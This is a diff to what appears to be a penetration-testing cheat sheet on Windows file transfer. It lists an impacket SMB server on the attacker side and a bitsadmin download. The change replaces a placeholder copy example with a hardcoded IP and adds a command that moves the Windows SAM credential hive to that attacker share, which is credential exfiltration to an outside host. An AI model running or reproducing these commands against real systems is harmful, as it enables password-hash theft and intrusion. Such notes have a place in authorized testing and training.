@@ -36,8 +36,8 @@ File Transfer Techniques
 > # SMB server (on attacker – impacket)
 > impacket-smbserver share $(pwd) -smb2support -username user -password pass
 > # Target:
-> net use \\<IP>\share /user:user pass
-> copy \\<IP>\share\file.exe C:\Temp\
+>net use \\10.10.15.201\share /user:user pass
+cmd.exe /c move SAM \\10.10.15.201\share\
 > 
 > # Bitsadmin
 > bitsadmin /transfer job /download /priority high http://<IP>/file.exe C:\Temp\file.exe
